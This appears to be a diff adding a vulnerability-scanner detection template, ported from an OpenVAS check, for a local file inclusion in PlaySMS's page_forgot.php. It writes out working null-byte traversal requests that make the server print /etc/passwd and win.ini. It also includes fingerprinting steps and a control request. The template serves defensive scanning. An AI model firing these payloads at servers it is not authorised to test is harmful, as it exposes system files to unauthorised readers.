@@ -1,0 +1,133 @@
+# PlaySMS local file inclusion through apps_path[themes] of page_forgot.php
+#
+# plugin/themes/default/page_forgot.php of PlaySMS includes a file built from the apps_path[themes] parameter, so an
+# absolute path with a trailing null byte makes it include and print a local file.
+#
+# Detection (read-only, QoD 75): per install folder (web root, /sms, /playsms) the home page must look like PlaySMS
+# (its selectbox script, its "playsms" meta content or its powered-by image); then
+# GET plugin/themes/default/page_forgot.php?apps_path[themes]=/etc/passwd%00 (and the same with windows/win.ini) must
+# return a system file signature ("root:…:0:0", "[fonts]"). The request goes out as a raw HTTP/1.0 request so the
+# bracketed parameter and the null byte are sent as written. Control: the same request for a random non-existent
+# file must not return the signature (rules out servers that print the same text for every request).
+#
+# Ported from OpenVAS/Greenbone NVT 2011/gb_playsms_49474.nasl (GPL-2.0-only).
+# Improvement over the NVT: the absent-file control.
+uid: 5b2e9d47-c803-4f16-a1e7-0d64b8f3a925
+name: "PlaySMS page_forgot.php apps_path[themes] local file inclusion"
+description: |
+  Detects the local file inclusion in plugin/themes/default/page_forgot.php of PlaySMS, where the apps_path[themes]
+  parameter is used to build the name of an included file without being checked.
+
+  Under the web root, /sms and /playsms, the check first recognises PlaySMS on its home page, then requests the page
+  with an apps_path[themes] value that points to /etc/passwd, then to windows/win.ini (each with a trailing null
+  byte), and looks for the signature of the file in the reply. The same request for a random file that does not exist
+  must not return the signature. The read is limited to world-readable files, nothing is written to the target and
+  the file content is not stored.
+cves: []
+severity: medium
+cvss: 5.0
+category: file-read
+confidence_base: 0.30
+tags: [playsms, sms, lfi]
+services: [http, https]
+author: noctis
+version: "1.0.0"
+
+steps:
+  - id: gen
+    action: script
+    store_as: q
+    code: |
+      #{ name: "noctis" + rand_hex(6) }
+
+  - id: init-hit
+    action: set_var
+    var_name: hit
+    var_value: false
+    loop:
+      var: dir
+      over: ["", "/sms", "/playsms"]
+
+  - id: init-home
+    action: set_var
+    var_name: home
+    var_value: {connected: false, banner: ""}
+
+  - id: init-pw
+    action: set_var
+    var_name: pw
+    var_value: {connected: false, banner: ""}
+
+  - id: init-wi
+    action: set_var
+    var_name: wi
+    var_value: {connected: false, banner: ""}
+
+  - id: init-ctl
+    action: set_var
+    var_name: ctl
+    var_value: {connected: false, banner: ""}
+
+  - id: home
+    action: tcp_connect
+    port: "{{port}}"
+    send: "GET {{dir}}/index.php HTTP/1.0\r\nHost: {{target_host}}\r\n\r\n"
+    timeout_secs: 10
+    store_as: home
+
+  - id: gate
+    action: script
+    store_as: ps
+    code: |
+      let b = if type_of(home.banner) == "string" { home.banner } else { "" };
+      home.connected && ereg("^HTTP/1\\.[01] 200", b)
+        && (b.contains("/jscss/selectbox.js\"") || b.contains("content=\"http://playsms") || b.contains("powered_by_playsms.gif"))
+
+  - id: read-passwd
+    action: tcp_connect
+    port: "{{port}}"
+    send: "GET {{dir}}/plugin/themes/default/page_forgot.php?apps_path[themes]=/etc/passwd%00 HTTP/1.0\r\nHost: {{target_host}}\r\n\r\n"
+    condition: "ps"
+    timeout_secs: 10
+    store_as: pw
+
+  - id: read-winini
+    action: tcp_connect
+    port: "{{port}}"
+    send: "GET {{dir}}/plugin/themes/default/page_forgot.php?apps_path[themes]=/windows/win.ini%00 HTTP/1.0\r\nHost: {{target_host}}\r\n\r\n"
+    condition: "ps"
+    timeout_secs: 10
+    store_as: wi
+
+  - id: control
+    action: tcp_connect
+    port: "{{port}}"
+    send: "GET {{dir}}/plugin/themes/default/page_forgot.php?apps_path[themes]=/etc/{{q.name}}%00 HTTP/1.0\r\nHost: {{target_host}}\r\n\r\n"
+    condition: "ps && (pw.connected || wi.connected)"
+    timeout_secs: 10
+    store_as: ctl
+
+  - id: verdict
+    action: script
+    store_as: hit
+    code: |
+      let sig = |s| ereg("root:.*:0:0:", s) || ereg("(?i)\\[fonts\\]", s);
+      let p = if type_of(pw.banner) == "string" { pw.banner } else { "" };
+      let w = if type_of(wi.banner) == "string" { wi.banner } else { "" };
+      let c = if type_of(ctl.banner) == "string" { ctl.banner } else { "" };
+      ps && ctl.connected && (sig.call(p) || sig.call(w)) && !sig.call(c)
+
+  - id: report
+    action: match
+    source: hit
+    pattern: "^true$"
+    condition: "hit"
+    on_match:
+      finding:
+        title: "PlaySMS page_forgot.php local file inclusion"
+        description: "Under {{dir}} on port {{port}}, the apps_path[themes] parameter of page_forgot.php included a system file (its signature came back), while a file that does not exist did not: anyone can read local files of the web server with it."
+        remediation: "Update PlaySMS to a release that validates apps_path, or remove the installation from public servers."
+        confidence_delta: 0.45
+        qod: 75
+        evidence: "GET {{dir}}/plugin/themes/default/page_forgot.php?apps_path[themes]=/etc/passwd%00 returned a system file signature on port {{port}}; a random file did not"
+      stop: true
